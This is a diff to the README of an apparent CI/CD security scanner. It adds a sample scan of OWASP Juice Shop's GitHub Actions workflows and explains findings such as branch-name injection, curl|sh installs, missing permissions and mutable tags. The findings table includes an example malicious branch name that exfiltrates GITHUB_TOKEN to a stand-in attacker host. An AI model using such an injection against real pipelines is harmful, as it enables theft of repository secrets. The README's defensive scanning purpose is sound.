@@ -2,26 +2,33 @@
 
 **CI/CD Security Scanner for GitHub Actions, GitLab CI, and Jenkins**
 
-Kryptonclaw detects 30+ attack patterns in CI/CD pipelines — the same vectors used in the HackerBot-Claw campaign (Feb 2026) that compromised workflows across Microsoft, DataDog, CNCF, and Trivy repositories. It scans workflow files via the GitHub API without cloning repos, supports org-wide batch scanning, and outputs SARIF for direct GitHub Code Scanning integration.
+Kryptonclaw detects 30+ attack patterns in CI/CD pipelines -- the same vectors used in the HackerBot-Claw campaign (Feb 2026) that compromised workflows across Microsoft, DataDog, CNCF, and Trivy repositories. It scans workflow files via the GitHub API without cloning repos, supports org-wide batch scanning, and outputs SARIF for direct GitHub Code Scanning integration.
 
 ```
-$ kryptonclaw scan --repo target-org/webapp
+$ kryptonclaw scan --repo juice-shop/juice-shop
 
-Kryptonclaw Scan Report: target-org/webapp
-Scanned 4 files across 1 repos in 1203ms
+Kryptonclaw Scan Report: juice-shop/juice-shop
+Scanned 12 files across 1 repos in 253ms
 
-Findings: 7 total (Critical: 2, High: 3, Medium: 2, Low: 0)
+Findings: 29 total (Critical: 0, High: 9, Medium: 20, Low: 0)
 --------------------------------------------------------------------------------
-[CRIT] pull_request_target with PR code checkout (HackerBot-Claw pattern) (KC-100)
-  Location: .github/workflows/ci.yml:12
-  Job 'build' uses pull_request_target trigger AND checks out PR code.
-  This grants the PR author write access to the repo and all secrets.
-  Fix: Never checkout PR code in pull_request_target workflows.
-  CWE: CWE-863
+[HIGH] Remote script execution (curl|bash, wget|sh) (KC-104)
+  Location: .github/workflows/ci.yml
+  Pipeline downloads and executes remote scripts via curl|bash or wget|sh.
+  An attacker who compromises the remote URL can execute arbitrary code.
+  Fix: Download scripts, verify checksums, then execute.
+  CWE: CWE-829
 
-[HIGH] Unpinned action reference (branch) (KC-002)
-  Location: .github/workflows/ci.yml:18
-  Action actions/checkout@main uses a mutable branch reference.
+[HIGH] Untrusted input in workflow expression (KC-101)
+  Location: .github/workflows/ci.yml
+  github.head_ref used in run: step — attacker-controlled branch names
+  can inject shell commands via crafted PR branch names.
+  Fix: Pass untrusted input via environment variable, not direct interpolation.
+  CWE: CWE-94
+
+[MED] Mutable tag reference (KC-003)
+  Location: .github/workflows/ci.yml
+  Action coverallsapp/github-action@v2 uses a mutable tag.
   Fix: Pin to a full commit SHA: uses: action@<40-char-sha>
   CWE: CWE-829
 ...
@@ -356,6 +363,57 @@ gh code-scanning upload scan.sarif --ref refs/heads/main
 | Local directory scan | < 1 second |
 
 Rate limits: Authenticated GitHub API allows 5,000 requests/hour. Each repo scan uses 2-10 API calls depending on workflow count. A 200-repo org scan uses roughly 1,000-2,000 API calls.
+
+---
+
+## Real-World Test: OWASP Juice Shop
+
+To validate detection accuracy, kryptonclaw was run against [OWASP Juice Shop](https://github.com/juice-shop/juice-shop) -- one of the most popular intentionally vulnerable web applications, maintained by the OWASP Foundation with 12 GitHub Actions workflow files.
+
+```
+$ kryptonclaw scan --repo juice-shop/juice-shop
+
+Kryptonclaw Scan Report: juice-shop/juice-shop
+Scanned 12 files across 1 repos in 253ms
+
+Findings: 29 total (Critical: 0, High: 9, Medium: 20, Low: 0)
+```
+
+### Findings Breakdown
+
+**HIGH severity (9 findings)**
+
+| Rule | File | Finding |
+|------|------|---------|
+| KC-104 | `ci.yml` | `curl \| bash` remote script execution -- Heroku CLI install via `curl https://cli-assets.heroku.com/install.sh \| sh` downloads and executes a remote script without checksum verification. If the Heroku CDN is compromised, arbitrary code runs inside the CI pipeline with full access to secrets. |
+| KC-101 | `ci.yml` | Branch name injection via `github.head_ref` -- the workflow interpolates `${{ github.head_ref }}` directly into a `run:` step. An attacker can craft a PR with a branch name like `` `curl attacker.com/steal?t=$GITHUB_TOKEN` `` to exfiltrate secrets. |
+| KC-101 | `codeql-analysis.yml` | Same `github.head_ref` injection pattern in the CodeQL analysis workflow. |
+| KC-101 | `rebase-nightly.yml` | Same pattern -- branch name interpolation in the nightly rebase workflow. |
+| KC-101 | `update-challenges.yml` | Same pattern in the challenge update workflow. |
+| KC-101 | `lint-fixer.yml` | Same pattern in the lint auto-fix workflow. |
+| KC-101 | `test-desktop-app.yml` | Same pattern in the Electron desktop app test workflow. |
+| KC-101 | `update-challenges-on-comment.yml` | Same pattern triggered by issue comments. |
+| KC-104 | `release.yml` | Second `curl \| bash` instance in the release workflow. |
+
+**MEDIUM severity (20 findings)**
+
+| Rule | Count | Finding |
+|------|-------|---------|
+| KC-007 | 10 | Missing `permissions:` block -- 10 of 12 workflow files have no explicit permissions declaration. When the repository's default token permissions are set to "read and write," every workflow runs with full write access to the repository, packages, and deployments. |
+| KC-003 | 6 | Mutable tag references -- Actions like `coverallsapp/github-action@v2`, `github/codeql-action/init@v3`, and `github/codeql-action/analyze@v3` use major version tags instead of full commit SHAs. If a tag is force-pushed by a compromised maintainer, the workflow silently runs different code. |
+| KC-004 | 4 | Artifact upload/download without verification -- `actions/upload-artifact` and `actions/download-artifact` used without checksum verification. Artifacts can be tampered with between upload and download in multi-job workflows. |
+
+### Key Takeaways
+
+1. **Branch name injection is systemic.** 7 of 12 workflows interpolate `github.head_ref` directly into shell commands. This is the same class of vulnerability that enabled the HackerBot-Claw campaign -- attackers control the branch name, and the branch name becomes code.
+
+2. **Remote script execution is a real supply chain risk.** The Heroku CLI install via `curl | sh` trusts a third-party CDN to deliver unmodified code. A compromised CDN or DNS hijack gives an attacker code execution inside CI with access to deployment credentials.
+
+3. **Missing permissions declarations are pervasive.** 10 of 12 workflows rely on repository defaults instead of explicitly scoping GITHUB_TOKEN permissions. The principle of least privilege is not applied.
+
+4. **Mutable action references enable silent supply chain attacks.** Using `@v2` or `@v3` instead of pinned commit SHAs means a compromised upstream action can inject malicious code into every workflow run without any visible change in the workflow file.
+
+5. **Scan completed in 253ms** via the GitHub Contents API -- no repository clone, no disk I/O, 12 files fetched and analyzed across 30+ detection rules.
 
 ---
 
